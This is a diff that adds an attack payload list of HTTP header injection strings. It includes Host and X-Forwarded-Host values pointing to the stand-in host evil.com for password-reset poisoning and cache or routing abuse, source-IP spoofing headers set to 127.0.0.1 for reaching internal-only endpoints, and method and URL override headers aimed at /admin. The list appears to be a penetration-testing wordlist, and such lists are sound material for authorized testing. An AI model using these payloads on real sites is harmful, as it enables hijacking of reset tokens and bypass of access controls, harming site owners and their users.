@@ -1,0 +1,28 @@
+# Header-based attacks — inject via HTTP headers (host, forwarded, override).
+# --- Host header injection (password-reset poisoning, routing, cache) ---
+Host: evil.com
+Host: TARGET
+X-Forwarded-Host: evil.com
+X-Host: evil.com
+Host: TARGET:80@evil.com
+# duplicate Host (second often used by the app)
+Host: TARGET
+Host: evil.com
+# --- Reach "internal only" endpoints / spoof source IP ---
+X-Forwarded-For: 127.0.0.1
+X-Forwarded-For: 127.0.0.1, 127.0.0.1
+X-Real-IP: 127.0.0.1
+X-Originating-IP: 127.0.0.1
+X-Remote-IP: 127.0.0.1
+X-Client-IP: 127.0.0.1
+Client-IP: 127.0.0.1
+X-Forwarded-Host: localhost
+# --- Method / URL override (bypass method or path filters) ---
+X-HTTP-Method-Override: PUT
+X-HTTP-Method: DELETE
+X-Original-URL: /admin
+X-Rewrite-URL: /admin
+# --- Auth/debug headers worth trying ---
+X-Forwarded-Scheme: http
+X-Custom-IP-Authorization: 127.0.0.1
+# password-reset poisoning: set Host: evil.com, trigger reset, link points to evil.com
